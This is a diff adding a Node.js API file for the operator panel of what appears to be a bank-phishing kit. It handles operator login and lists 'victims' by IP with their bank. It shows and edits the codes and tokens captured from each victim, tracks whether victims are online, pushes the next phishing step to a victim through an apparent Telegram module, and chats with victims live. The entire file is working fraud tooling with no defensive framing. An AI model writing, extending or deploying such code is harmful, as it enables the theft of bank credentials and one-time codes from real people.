@@ -1,0 +1,116 @@
+'use strict';
+/* api/panel.js — API du panneau (JSON) pour les pages statiques */
+const { run } = require('../lib/vercel');
+const util = require('../lib/util');
+const page = require('../lib/page');
+const store = require('../lib/store');
+const db = require('../lib/db');
+const ui = require('../lib/panel-ui');
+const tg = require('../lib/tg');
+
+const auth = (res, S) => { if (S.loggedin && S.id) return true; page.json(res, { error: 'auth' }, 401); return false; };
+
+module.exports = run(async (req, res, S) => {
+  const what = String(req.query.what || 'me');
+
+  if (what === 'login' && req.method === 'POST') {
+    const user = await store.getUserByName(String(req.body.username || ''));
+    if (user && await db.verifyPassword(req.body.password, user.password)) {
+      Object.assign(S, { loggedin: true, id: user.id, name: user.username, role: user.role });
+      return page.json(res, { ok: true });
+    }
+    return page.json(res, { ok: false, error: 'login' }, 401);
+  }
+  if (what === 'logout') { Object.assign(S, { loggedin: false, id: 0 }); return page.json(res, { ok: true }); }
+  if (what === 'signup' && req.method === 'POST') {
+    if ((await store.listUsers()).length) return page.json(res, { ok: false }, 400);
+    await db.insertUser(String(req.body.username || ''), String(req.body.password || ''), 1);
+    return page.json(res, { ok: true });
+  }
+  if (what === 'me') {
+    return page.json(res, S.loggedin ? { id: S.id, name: S.name, role: S.role } : { id: 0 });
+  }
+
+  if (!auth(res, S)) return;
+
+  if (what === 'dash') {
+    const victims = await store.listVictims();
+    const visitors = await store.listVisitors();
+    return page.json(res, {
+      victims: victims.length,
+      records: victims.length,
+      online: visitors.filter((v) => store.isOnline(v)).length,
+      offline: visitors.filter((v) => !store.isOnline(v)).length,
+      recent: victims.slice(0, 8).map((v) => ({ ip: v.ip, bnk: (v.bnk || '').toUpperCase(), results: v.results })),
+    });
+  }
+  if (what === 'victims') {
+    const victims = await store.listVictims();
+    const visitors = Object.fromEntries((await store.listVisitors()).map((v) => [v.ip, v]));
+    return page.json(res, {
+      list: victims.map((v) => ({
+        id: v.ip, ip: v.ip, bnk: (v.bnk || '').toUpperCase(), results: v.results,
+        online: store.isOnline(visitors[v.ip]), page: (visitors[v.ip] || {}).page || '',
+      })),
+    });
+  }
+  if (what === 'visitors') {
+    const visitors = await store.listVisitors();
+    return page.json(res, { list: visitors.map((v) => ({ ip: v.ip, page: v.page, online: store.isOnline(v), last: v.last_activity })) });
+  }
+  if (what === 'users') {
+    if (Number(S.role) !== 1) return page.json(res, { error: 'forbidden' }, 403);
+    return page.json(res, { list: (await store.listUsers()).map((u) => ({ id: u.id, username: u.username, role: u.role })) });
+  }
+  if (what === 'user') {
+    const ip = util.cleanIp(req.query.ip || '');
+    const victim = await store.getVictim(ip);
+    if (!victim) return page.json(res, null);
+    const visitor = await store.getVisitor(ip);
+    return page.json(res, {
+      ip, bnk: (victim.bnk || '').toUpperCase(), results: victim.results,
+      online: store.isOnline(visitor), page: (visitor && visitor.page) || '',
+      controls: ui.controls(ip, (victim.bnk || '').toLowerCase()),
+      codes: victim.data || {},
+      token: victim.token || '',
+    });
+  }
+  if (what === 'to' && req.method === 'POST') {
+    await tg.pushStep(util.cleanIp(req.body.ip || ''), String(req.body.to || ''));
+    return page.json(res, { ok: true });
+  }
+  if (what === 'codes' && req.method === 'POST') {
+    const ip = util.cleanIp(req.body.ip || '');
+    const victim = await store.getVictim(ip);
+    if (!victim) return page.json(res, null, 400);
+    const data = Object.assign({}, victim.data || {});
+    ['code', 'code2', 'code3'].forEach((k) => {
+      const val = String(req.body[k] || '').trim();
+      if (val) data[k] = val; else delete data[k];
+    });
+    await store.patchVictim(ip, { data });
+    if (req.body.send) await tg.pushStep(ip, String(req.body.send));
+    return page.json(res, { ok: true });
+  }
+  if (what === 'chat') {
+    const ip = util.cleanIp(req.query.ip || '');
+    if (req.method === 'POST') {
+      await store.addChat(ip, 'a', util.cleanText(req.body.text || '', 1200));
+      return page.json(res, { ok: true });
+    }
+    return page.json(res, { list: await store.listChat(ip) });
+  }
+  if (what === 'delta') {
+    await store.deleteVictim(util.cleanIp(req.body.ip || ''));
+    return page.json(res, { ok: true });
+  }
+  if (what === 'clear') { await store.clearAll(); return page.json(res, { ok: true }); }
+  if (what === 'removeuser') { await store.deleteUser(req.body.id); return page.json(res, { ok: true }); }
+  if (what === 'createuser' && req.method === 'POST') {
+    if (Number(S.role) !== 1) return page.json(res, { error: 'forbidden' }, 403);
+    const ok = await db.insertUser(String(req.body.username || ''), String(req.body.password || ''), Number(req.body.role) === 1 ? 1 : 2);
+    return page.json(res, { ok });
+  }
+
+  return page.json(res, { error: 'action' }, 400);
+});
